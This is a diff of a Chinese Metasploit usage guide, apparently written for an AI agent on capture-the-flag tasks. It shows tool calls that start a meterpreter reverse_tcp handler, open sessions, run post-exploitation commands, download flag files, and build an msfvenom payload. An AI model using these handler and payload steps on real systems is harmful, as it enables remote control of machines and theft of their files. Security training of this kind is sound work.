@@ -179,7 +179,7 @@ interactive_session(action="start", session_name="msf_handler", command="msfcons
 
 等待 15-20 秒让 msfconsole 加载完毕，然后配置 handler：
 
-```
+```text
 interactive_session(action="send", session_name="msf_handler", command="use exploit/multi/handler", wait=3)
 interactive_session(action="send", session_name="msf_handler", command="set PAYLOAD windows/x64/meterpreter/reverse_tcp", wait=2)
 interactive_session(action="send", session_name="msf_handler", command="set LHOST 0.0.0.0", wait=2)
@@ -190,7 +190,7 @@ interactive_session(action="send", session_name="msf_handler", command="exploit 
 
 Handler 现在在后台监听。可以随时 `read` 检查是否有 session 回连：
 
-```
+```text
 interactive_session(action="read", session_name="msf_handler")
 ```
 
@@ -200,7 +200,7 @@ interactive_session(action="read", session_name="msf_handler")
 
 **Step 4: 确认 session**
 
-```
+```text
 interactive_session(action="send", session_name="msf_handler", command="sessions -l", wait=3)
 ```
 
@@ -210,7 +210,7 @@ interactive_session(action="send", session_name="msf_handler", command="sessions
 
 如果你确定只需要监听不需要后续交互，也可以用一条命令启动：
 
-```
+```text
 interactive_session(action="start", session_name="msf_handler", command="msfconsole -q -x 'use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST 0.0.0.0; set LPORT 4444; set ExitOnSession false; exploit'")
 ```
 
@@ -225,7 +225,7 @@ transports 见
 
 ### 进入 session 并收集信息
 
-```
+```text
 interactive_session(action="send", session_name="msf_handler", command="sessions -i 1", wait=3)
 interactive_session(action="send", session_name="msf_handler", command="sysinfo", wait=3)
 interactive_session(action="send", session_name="msf_handler", command="getuid", wait=3)
@@ -234,7 +234,7 @@ interactive_session(action="send", session_name="msf_handler", command="ipconfig
 
 ### 常用后渗透操作
 
-```
+```text
 # 文件系统操作
 interactive_session(action="send", session_name="msf_handler", command="ls C:\\Users\\", wait=3)
 interactive_session(action="send", session_name="msf_handler", command="download C:\\flag.txt /tmp/flag.txt", wait=5)
@@ -256,7 +256,7 @@ interactive_session(action="send", session_name="msf_handler", command="backgrou
 
 ### 会话管理
 
-```
+```text
 # 列出所有 sessions
 interactive_session(action="send", session_name="msf_handler", command="sessions -l", wait=3)
 
@@ -286,7 +286,7 @@ msfvenom -p linux/x64/exec CMD="cat /flag > /tmp/result.txt" -f elf -o cmd.elf
 
 ## 决策树：一行式 vs interactive_session
 
-```
+```text
 你要用 MSF 做什么？
 │
 ├─ 执行单个 exploit（EternalBlue、Tomcat upload 等）
